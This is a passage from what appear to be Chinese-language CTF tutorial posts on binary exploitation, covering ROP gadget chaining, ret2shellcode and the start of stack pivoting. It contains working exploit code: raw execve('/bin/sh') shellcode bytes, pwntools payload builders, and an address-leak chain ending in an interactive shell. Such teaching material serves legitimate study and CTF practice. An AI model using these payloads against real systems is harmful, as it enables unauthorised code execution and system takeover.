+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 add esp, n; ret</span></span><br><span class="line"><span class="comment"># 假设调用了需要 1 个参数（4字节）的函数</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(printf_addr)      <span class="comment"># 调用 printf</span></span><br><span class="line">payload += p32(add_esp_4_ret)    <span class="comment"># add esp, 4; ret（清理1个参数）</span></span><br><span class="line">payload += p32(format_str_addr)  <span class="comment"># printf 的参数</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 pop; ret（更灵活）</span></span><br><span class="line"><span class="comment"># 查找 pop eax; ret 或 pop ebx; ret 等</span></span><br><span class="line">pop_eax = rop.find_gadget([<span class="string">&#x27;pop eax&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(printf_addr)      <span class="comment"># 调用 printf</span></span><br><span class="line">payload += p32(pop_eax)          <span class="comment"># pop eax; ret（弹出返回地址）</span></span><br><span class="line">payload += p32(format_str_addr)  <span class="comment"># printf 的参数</span></span><br><span class="line"><span class="comment"># 注意：这种方法会丢失返回地址，通常用于最后一步</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：调用多个需要清理的函数</span></span><br><span class="line"><span class="comment"># 使用 add esp, 8; ret 清理两个参数</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(func1_addr)       <span class="comment"># 调用第一个函数</span></span><br><span class="line">payload += p32(add_esp_4_ret)    <span class="comment"># 清理第一个函数的参数</span></span><br><span class="line">payload += p32(func2_addr)       <span class="comment"># 调用第二个函数</span></span><br><span class="line">payload += p32(add_esp_4_ret)    <span class="comment"># 清理第二个函数的参数</span></span><br></pre></td></tr></table></figure>
+<p><strong>查找栈清理 Gadget</strong>：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 查找 add esp, n; ret</span></span><br><span class="line">ROPgadget --binary ./binary --only <span class="string">&quot;add|ret&quot;</span> | grep <span class="string">&quot;add esp&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 常见形式：</span></span><br><span class="line"><span class="comment"># add esp, 4; ret    # 清理1个参数（4字节）</span></span><br><span class="line"><span class="comment"># add esp, 8; ret    # 清理2个参数（8字节）</span></span><br><span class="line"><span class="comment"># add esp, 0xc; ret  # 清理3个参数（12字节）</span></span><br><span class="line"><span class="comment"># add esp, 0x10; ret # 清理4个参数（16字节）</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 或者使用 pop 指令</span></span><br><span class="line">ROPgadget --binary ./binary --only <span class="string">&quot;pop|ret&quot;</span></span><br></pre></td></tr></table></figure>
+<p><strong>实际示例</strong>：调用 <code>printf</code> 后继续执行</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 假设需要调用 printf(&quot;%s&quot;, str)，然后继续执行</span></span><br><span class="line">pop_ebx = rop.find_gadget([<span class="string">&#x27;pop ebx&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line">add_esp_8 = rop.find_gadget([<span class="string">&#x27;add esp&#x27;</span>, <span class="string">&#x27;8&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]  <span class="comment"># 清理2个参数</span></span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(printf_plt)       <span class="comment"># 调用 printf</span></span><br><span class="line">payload += p32(add_esp_8)        <span class="comment"># add esp, 8; ret（清理2个参数）</span></span><br><span class="line">payload += p32(format_str_addr)  <span class="comment"># printf 的第一个参数</span></span><br><span class="line">payload += p32(str_addr)         <span class="comment"># printf 的第二个参数</span></span><br><span class="line">payload += p32(next_gadget)      <span class="comment"># 继续执行下一个 gadget</span></span><br></pre></td></tr></table></figure>
+<h3 id="关键技巧-5">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>Gadget 查找策略</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">优先查找常用的 gadget（pop rdi, pop rsi, pop rdx）</li>
+<li class="lvl-5">如果找不到直接 gadget，可以组合多个简单 gadget</li>
+<li class="lvl-5">使用 <code>ret</code> gadget 进行栈对齐（64位）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>参数设置技巧</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>64位</strong>：按顺序设置 rdi, rsi, rdx, rcx, r8, r9</li>
+<li class="lvl-5"><strong>32位</strong>：从右到左压栈，注意栈清理</li>
+<li class="lvl-5">如果参数是 NULL，可以使用 <code>pop rax; ret</code> + <code>xor rax, rax; ret</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>链式调用</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 调用多个函数</span></span><br><span class="line">payload += p64(pop_rdi) + p64(arg1) + p64(func1)</span><br><span class="line">payload += p64(pop_rdi) + p64(arg2) + p64(func2)</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>处理返回值</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">如果函数有返回值，可以使用 <code>mov</code> gadget 保存</li>
+<li class="lvl-5">通常最后一步调用 system/execve，不需要处理返回值</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>栈对齐（64位）</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">在关键函数调用前添加 <code>ret</code> gadget 确保栈对齐</li>
+<li class="lvl-5">计算栈指针位置，确保是16的倍数</li>
+</ul>
+</li>
+</ol>
+<h3 id="常见问题-5">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>找不到合适的 gadget</strong>：尝试组合多个简单 gadget，或使用其他函数</p>
+</li>
+<li class="lvl-2">
+<p><strong>栈空间不足</strong>：使用 stack pivot 技术迁移栈</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址泄露</strong>：如果开启 PIE/ASLR，需要先泄露地址</p>
+</li>
+<li class="lvl-2">
+<p><strong>32位栈清理</strong>：注意调用约定，使用正确的栈清理 gadget</p>
+</li>
+<li class="lvl-2">
+<p><strong>参数构造</strong>：某些参数（如结构体）需要特殊构造</p>
+</li>
+</ul>
+<h3 id="进阶技巧-2">进阶技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>SROP（Sigreturn ROP）</strong>：利用 sigreturn 系统调用一次性设置所有寄存器</p>
+</li>
+<li class="lvl-3">
+<p><strong>JOP（Jump-Oriented Programming）</strong>：使用间接跳转而非返回</p>
+</li>
+<li class="lvl-3">
+<p><strong>BROP（Blind ROP）</strong>：在不知道程序内容的情况下进行 ROP 攻击</p>
+</li>
+<li class="lvl-3">
+<p><strong>GOT 表劫持</strong>：通过 ROP 修改 GOT 表，改变函数行为</p>
+</li>
+</ol>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>pwn</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pwn ret2shellcode</title>
+    <url>/2026/01/20/Pwn-ret2shellcode/</url>
+    <content><![CDATA[<h2 id="攻击原理-5">攻击原理</h2>
+<h3 id="ret2shellcode-的基本概念">ret2shellcode 的基本概念</h3>
+<p><strong>ret2shellcode（Return to Shellcode）</strong> 是最经典的栈溢出利用技术之一，核心思想是：</p>
+<ol>
+<li class="lvl-3">
+<p>将精心构造的 <strong>shellcode</strong>（机器码）写入到可执行的内存区域</p>
+</li>
+<li class="lvl-3">
+<p>通过栈溢出覆盖返回地址，跳转到 shellcode 的起始地址</p>
+</li>
+<li class="lvl-3">
+<p>程序执行 shellcode，通常用于获取 shell 或执行其他恶意操作</p>
+</li>
+</ol>
+<h3 id="Shellcode-简介">Shellcode 简介</h3>
+<p><strong>Shellcode</strong> 是一段用于实现特定功能的机器码，通常非常精简。最常见的 shellcode 是用于执行 <code>/bin/sh</code> 获取 shell：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 64位 Linux execve(&quot;/bin/sh&quot;, NULL, NULL)</span></span><br><span class="line">shellcode = <span class="string">b&quot;\x48\x31\xf6\x56\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x57\x54\x5f\x6a\x3b\x58\x99\x0f\x05&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 或者使用 pwntools 生成</span></span><br><span class="line">shellcode = asm(shellcraft.sh())</span><br></pre></td></tr></table></figure>
+<h3 id="ret2shellcode-的前提条件">ret2shellcode 的前提条件</h3>
+<p>ret2shellcode 攻击需要满足以下条件：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>栈可执行（No NX）</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">程序必须没有开启 NX（No Execute）保护</li>
+<li class="lvl-5">栈必须被标记为可执行</li>
+<li class="lvl-5">可以通过 <code>checksec</code> 检查：<code>Stack: No canary found, NX: NX disabled</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>能够写入 shellcode</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">存在可以写入数据的漏洞（gets、read、scanf 等）</li>
+<li class="lvl-5">能够将 shellcode 写入到可执行的内存区域</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>能够控制返回地址</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">存在栈溢出漏洞</li>
+<li class="lvl-5">能够覆盖返回地址</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>知道 shellcode 地址</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">如果栈地址固定（No PIE），可以直接计算</li>
+<li class="lvl-5">如果栈地址随机（PIE/ASLR），需要泄露栈地址</li>
+</ul>
+</li>
+</ol>
+<h3 id="攻击原理详解">攻击原理详解</h3>
+<h4 id="栈上的-shellcode-布局">栈上的 shellcode 布局</h4>
+<p>当 shellcode 被写入栈上时，内存布局如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">高地址</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        |  ← 覆盖为 shellcode 地址</span><br><span class="line">+------------------+</span><br><span class="line">|   保存的rbp       |  ← 可能被覆盖</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量区域    |</span><br><span class="line">|   ...            |</span><br><span class="line">|   shellcode      |  ← shellcode 写入的位置</span><br><span class="line">|   ...            |</span><br><span class="line">+------------------+</span><br><span class="line">低地址</span><br></pre></td></tr></table></figure>
+<h4 id="攻击流程-2">攻击流程</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>写入 shellcode</strong>：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 通过栈溢出或其他方式将 shellcode 写入栈</span></span><br><span class="line"><span class="comment"># shellcode 通常写入到缓冲区中</span></span><br><span class="line">payload = shellcode + <span class="string">b&#x27;A&#x27;</span> * (offset - <span class="built_in">len</span>(shellcode))</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>覆盖返回地址</strong>：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 计算 shellcode 的地址</span></span><br><span class="line"><span class="comment"># 方法1：如果栈地址固定，可以直接计算</span></span><br><span class="line">shellcode_addr = buffer_addr  <span class="comment"># 或 buffer_addr + offset</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：如果栈地址随机，需要泄露</span></span><br><span class="line"><span class="comment"># 先泄露某个栈地址，然后计算相对偏移</span></span><br><span class="line"></span><br><span class="line">payload += p64(shellcode_addr)  <span class="comment"># 覆盖返回地址</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>执行 shellcode</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">函数返回时，<code>ret</code> 指令弹出返回地址到 <code>rip</code></li>
+<li class="lvl-5">程序跳转到 shellcode 地址</li>
+<li class="lvl-5">CPU 开始执行 shellcode 的机器码</li>
+<li class="lvl-5">shellcode 执行，获取 shell 或完成其他操作</li>
+</ul>
+</li>
+</ol>
+<h3 id="地址获取方法">地址获取方法</h3>
+<h4 id="方法1：直接计算（No-PIE-No-ASLR）">方法1：直接计算（No PIE + No ASLR）</h4>
+<p>如果程序没有 PIE 保护，栈地址相对固定，可以直接计算：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 通过调试确定缓冲区地址</span></span><br><span class="line"><span class="comment"># gdb 中：print $rsp 或 x/10gx $rsp</span></span><br><span class="line">buffer_addr = <span class="number">0x7fffffffe000</span>  <span class="comment"># 示例地址</span></span><br><span class="line">shellcode_addr = buffer_addr</span><br></pre></td></tr></table></figure>
+<h4 id="方法2：泄露栈地址（ASLR-开启）">方法2：泄露栈地址（ASLR 开启）</h4>
+<p>如果开启了 ASLR，栈地址随机，需要泄露：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 第一次溢出：泄露栈地址</span></span><br><span class="line">payload1 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload1 += p64(pop_rdi) + p64(elf.got[<span class="string">&#x27;puts&#x27;</span>])  <span class="comment"># 泄露某个地址</span></span><br><span class="line">payload1 += p64(elf.plt[<span class="string">&#x27;puts&#x27;</span>])</span><br><span class="line">payload1 += p64(main_addr)</span><br><span class="line"></span><br><span class="line">io.sendline(payload1)</span><br><span class="line">leaked_addr = u64(io.recvuntil(<span class="string">b&#x27;\n&#x27;</span>, drop=<span class="literal">True</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 计算 shellcode 地址（需要知道相对偏移）</span></span><br><span class="line">shellcode_addr = leaked_addr - offset</span><br></pre></td></tr></table></figure>
+<h4 id="方法3：利用环境变量">方法3：利用环境变量</h4>
+<p>在某些情况下，可以将 shellcode 写入环境变量，环境变量地址相对固定：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 设置环境变量</span></span><br><span class="line">os.environ[<span class="string">&#x27;SHELLCODE&#x27;</span>] = shellcode</span><br><span class="line"></span><br><span class="line"><span class="comment"># 在程序中泄露环境变量地址，或通过调试确定</span></span><br></pre></td></tr></table></figure>
+<h3 id="攻击示意图-3">攻击示意图</h3>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">正常执行：</span><br><span class="line">func() → 执行函数体 → ret → 返回调用者</span><br><span class="line"></span><br><span class="line">ret2shellcode 攻击：</span><br><span class="line">func() → gets(buffer) → 写入 shellcode</span><br><span class="line">  ↓</span><br><span class="line">栈溢出覆盖返回地址为 shellcode 地址</span><br><span class="line">  ↓</span><br><span class="line">ret → 跳转到 shellcode</span><br><span class="line">  ↓</span><br><span class="line">执行 shellcode → 获取 shell</span><br></pre></td></tr></table></figure>
+<h3 id="关键要点-4">关键要点</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>NX 保护</strong>：ret2shellcode 要求栈可执行，如果开启了 NX，需要使用 ret2libc 等其他技术</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址精度</strong>：必须准确知道 shellcode 的地址，地址错误会导致程序崩溃</p>
+</li>
+<li class="lvl-2">
+<p><strong>shellcode 长度</strong>：确保缓冲区足够大，能够容纳 shellcode</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址泄露</strong>：如果栈地址随机，需要先泄露地址再计算 shellcode 位置</p>
+</li>
+<li class="lvl-2">
+<p><strong>shellcode 生成</strong>：可以使用 pwntools 的 <code>shellcraft</code> 模块生成，或使用现成的 shellcode</p>
+</li>
+</ul>
+<h2 id="例题-5">例题</h2>
+<h3 id="-3"></h3>
+<h2 id="思路总结-5">思路总结</h2>
+<p>ret2shellcode 是最基础的栈溢出利用技术，通过将 shellcode 写入可执行内存并跳转执行来实现攻击。核心思路是&quot;写入-定位-跳转&quot;。</p>
+<h3 id="攻击步骤-5">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>检查程序保护机制</strong></p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">checksec ./binary</span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>关键</strong>：必须 <code>NX: NX disabled</code>（栈可执行）</li>
+<li class="lvl-5">最好 <code>No canary</code>（无栈保护）</li>
+<li class="lvl-5">PIE 保护不影响，但需要泄露地址</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>分析漏洞点</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">寻找可以写入数据的函数：<code>gets</code>、<code>read</code>、<code>scanf</code> 等</li>
+<li class="lvl-5">确认缓冲区大小，确保能够容纳 shellcode</li>
+<li class="lvl-5">确认存在栈溢出，能够覆盖返回地址</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>生成或准备 shellcode</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法1：使用 pwntools 生成</span></span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span>  <span class="comment"># 或 &#x27;i386&#x27;</span></span><br><span class="line">shellcode = asm(shellcraft.sh())  <span class="comment"># 生成 execve(&quot;/bin/sh&quot;)</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用现成的 shellcode</span></span><br><span class="line"><span class="comment"># 64位 Linux</span></span><br><span class="line">shellcode = <span class="string">b&quot;\x48\x31\xf6\x56\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x57\x54\x5f\x6a\x3b\x58\x99\x0f\x05&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：自定义 shellcode（使用 shellcraft）</span></span><br><span class="line">shellcode = asm(shellcraft.execve(<span class="string">&#x27;/bin/sh&#x27;</span>))</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>确定 shellcode 地址</strong></p>
+<p><strong>情况1：栈地址固定（No PIE + No ASLR）</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 通过 gdb 调试确定缓冲区地址</span></span><br><span class="line"><span class="comment"># gdb ./binary</span></span><br><span class="line"><span class="comment"># (gdb) b func  # 在漏洞函数处下断点</span></span><br><span class="line"><span class="comment"># (gdb) r</span></span><br><span class="line"><span class="comment"># (gdb) print $rsp  # 查看栈指针</span></span><br><span class="line"><span class="comment"># (gdb) x/10gx $rsp  # 查看栈内容</span></span><br><span class="line"></span><br><span class="line">buffer_addr = <span class="number">0x7fffffffe000</span>  <span class="comment"># 从调试中获得</span></span><br><span class="line">shellcode_addr = buffer_addr  <span class="comment"># shellcode 通常从缓冲区开始</span></span><br></pre></td></tr></table></figure>
+<p><strong>情况2：栈地址随机（ASLR 开启）</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 需要先泄露栈地址</span></span><br><span class="line"><span class="comment"># 第一次溢出：泄露某个栈地址</span></span><br><span class="line">payload1 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload1 += p64(pop_rdi) + p64(some_stack_addr)  <span class="comment"># 泄露栈上某个地址</span></span><br><span class="line">payload1 += p64(elf.plt[<span class="string">&#x27;puts&#x27;</span>])</span><br><span class="line">payload1 += p64(main_addr)  <span class="comment"># 返回 main，准备第二次溢出</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload1)</span><br><span class="line">leaked_addr = u64(io.recvuntil(<span class="string">b&#x27;\n&#x27;</span>, drop=<span class="literal">True</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 计算 shellcode 地址（需要知道相对偏移）</span></span><br><span class="line"><span class="comment"># 通过调试确定偏移量</span></span><br><span class="line">shellcode_addr = leaked_addr - offset</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>构造 payload</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 计算偏移量</span></span><br><span class="line">offset = <span class="number">0x30</span> + <span class="number">0x8</span>  <span class="comment"># 缓冲区大小 + saved rbp</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 构造 payload</span></span><br><span class="line">payload = shellcode                    <span class="comment"># shellcode 放在前面</span></span><br><span class="line">payload += <span class="string">b&#x27;A&#x27;</span> * (offset - <span class="built_in">len</span>(shellcode))  <span class="comment"># 填充到 saved rbp</span></span><br><span class="line">payload += p64(shellcode_addr)         <span class="comment"># 覆盖返回地址</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 注意：如果 shellcode 地址在缓冲区中间，需要相应调整</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>发送 payload 并获取 shell</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">io.sendline(payload)</span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="关键技巧-4">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>Shellcode 的放置位置</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>放在缓冲区开头</strong>：最简单，<code>shellcode_addr = buffer_addr</code></li>
+<li class="lvl-5"><strong>放在缓冲区中间</strong>：如果开头有其他数据，需要计算偏移</li>
+<li class="lvl-5"><strong>放在环境变量</strong>：某些情况下可以放在环境变量中</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>地址计算技巧</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 如果 shellcode 在缓冲区开头</span></span><br><span class="line">shellcode_addr = buffer_addr</span><br><span class="line"></span><br><span class="line"><span class="comment"># 如果 shellcode 在缓冲区中间（偏移 offset）</span></span><br><span class="line">shellcode_addr = buffer_addr + offset</span><br><span class="line"></span><br><span class="line"><span class="comment"># 如果通过泄露计算</span></span><br><span class="line"><span class="comment"># 需要知道泄露地址与 shellcode 的相对偏移</span></span><br><span class="line">shellcode_addr = leaked_addr - known_offset</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>处理地址随机化（ASLR）</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>泄露栈地址</strong>：通过格式化字符串或栈溢出泄露</li>
+<li class="lvl-5"><strong>计算相对偏移</strong>：通过调试确定固定偏移量</li>
+<li class="lvl-5"><strong>多次尝试</strong>：某些情况下可以暴力尝试（不推荐）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>Shellcode 优化</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 避免坏字符（如 \x00、\x0a、\x0d）</span></span><br><span class="line">shellcode = asm(shellcraft.sh())</span><br><span class="line"><span class="comment"># 如果输入函数是 gets，需要避免 \x0a（换行符）</span></span><br><span class="line"><span class="comment"># 如果输入函数是 scanf，需要避免空格等</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用编码避免坏字符</span></span><br><span class="line"><span class="comment"># 或使用其他 shellcode</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>调试技巧</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 在 payload 中添加调试信息</span></span><br><span class="line"><span class="comment"># 例如：在 shellcode 前添加 int3（\xcc）触发断点</span></span><br><span class="line">debug_shellcode = <span class="string">b&#x27;\xcc&#x27;</span> + shellcode</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用 gdb 动态调试</span></span><br><span class="line"><span class="comment"># gdb ./binary</span></span><br><span class="line"><span class="comment"># (gdb) b *func+xxx  # 在返回前下断点</span></span><br><span class="line"><span class="comment"># (gdb) x/20gx $rsp  # 查看栈内容，确认 shellcode 和返回地址</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>处理栈对齐</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">64位系统调用时要求栈16字节对齐</li>
+<li class="lvl-5">如果 shellcode 中的系统调用失败，可能是对齐问题</li>
+<li class="lvl-5">可以在 shellcode 前添加 <code>sub rsp, 8</code> 等指令调整</li>
+</ul>
+</li>
+</ol>
+<h3 id="常见问题-4">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>NX 保护开启</strong>：如果栈不可执行，无法使用 ret2shellcode，需要改用 ret2libc</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址计算错误</strong>：使用 gdb 仔细调试，确认 shellcode 的实际地址</p>
+</li>
+<li class="lvl-2">
+<p><strong>Shellcode 执行失败</strong>：检查 shellcode 是否完整写入，地址是否正确</p>
+</li>
+<li class="lvl-2">
+<p><strong>坏字符问题</strong>：某些输入函数对特殊字符敏感，需要避免或编码</p>
+</li>
+<li class="lvl-2">
+<p><strong>栈对齐问题</strong>：64位系统调用需要栈对齐，在 shellcode 中处理对齐</p>
+</li>
+<li class="lvl-2">
+<p><strong>ASLR 绕过</strong>：需要泄露栈地址，或寻找其他可执行区域（如可执行的堆）</p>
+</li>
+</ul>
+<h3 id="与其他技术对比">与其他技术对比</h3>
+<table>
+<thead>
+<tr>
+<th>技术</th>
+<th>前提条件</th>
+<th>适用场景</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>ret2shellcode</strong></td>
+<td>栈可执行（No NX）</td>
+<td>最简单直接，适合入门</td>
+</tr>
+<tr>
+<td><strong>ret2text</strong></td>
+<td>程序中有后门函数</td>
+<td>程序提供现成函数</td>
+</tr>
+<tr>
+<td><strong>ret2libc</strong></td>
+<td>可泄露 libc 地址</td>
+<td>NX 开启时的标准方法</td>
+</tr>
+<tr>
+<td><strong>ret2syscall</strong></td>
+<td>可构造 ROP 链</td>
+<td>复杂但灵活</td>
+</tr>
+</tbody>
+</table>
+<h3 id="进阶技巧">进阶技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>使用其他可执行区域</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">如果栈不可执行，但堆可执行，可以将 shellcode 写入堆</li>
+<li class="lvl-5">某些程序有可执行的 data 段或 bss 段</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>Shellcode 编码</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">使用编码技术绕过坏字符检测</li>
+<li class="lvl-5">使用 alphanumeric shellcode（纯字母数字）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>多阶段利用</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">第一阶段：写入 shellcode</li>
+<li class="lvl-5">第二阶段：跳转执行 shellcode</li>
+</ul>
+</li>
+</ol>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>pwn</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pwn stack pivot</title>
+    <url>/2026/01/13/Pwn-stack-pivot/</url>
+    <content><![CDATA[<h2 id="攻击原理-3">攻击原理</h2>
+<h3 id="Stack-Pivot-的提出背景">Stack Pivot 的提出背景</h3>
+<p>在实际的栈溢出利用中，经常会遇到以下情况：</p>
+<ol>
+<li class="lvl-3">
+<p><strong>溢出空间有限</strong>：缓冲区很小，只能覆盖返回地址和少量数据，不足以构造完整的 ROP 链</p>
+</li>
+<li class="lvl-3">
+<p><strong>需要大量 ROP Gadget</strong>：复杂的攻击（如 ret2libc）需要多个 gadget 和参数，栈空间不足</p>
+</li>
+<li class="lvl-3">
+<p><strong>栈上数据不可控</strong>：虽然可以覆盖返回地址，但栈上的其他数据无法完全控制</p>
+</li>
+</ol>
+<p><strong>Stack Pivot（栈迁移）</strong> 技术通过修改栈指针 <code>rsp</code>，将栈迁移到其他可控制的内存区域（如 bss 段、堆、data 段等），从而获得更大的空间来构造完整的 ROP 链。</p>
+<h3 id="栈迁移的核心原理">栈迁移的核心原理</h3>
+<p>栈迁移的核心是修改 <code>rsp</code> 寄存器，使其指向我们可控的内存区域。关键指令：</p>
+<ol>
+<li class="lvl-3">
+<p><strong><code>leave; ret</code> 指令</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">leave  ; 等价于 mov rsp, rbp; pop rbp</span><br><span class="line">ret    ; pop rip</span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5"><code>leave</code> 会将 <code>rbp</code> 的值赋给 <code>rsp</code>，然后弹出 <code>rbp</code></li>
+<li class="lvl-5">如果我们能控制 <code>rbp</code>，就能控制新的 <code>rsp</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong><code>xchg rsp, rax; ret</code> 等指令</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">直接交换 <code>rsp</code> 和 <code>rax</code> 的值</li>
+<li class="lvl-5">需要先通过 gadget 将目标地址放入 <code>rax</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong><code>mov rsp, rbp; ret</code> 或 <code>mov rsp, rax; ret</code></strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">直接将寄存器值赋给 <code>rsp</code></li>
+</ul>
+</li>
+</ol>
+<h3 id="栈迁移的攻击流程">栈迁移的攻击流程</h3>
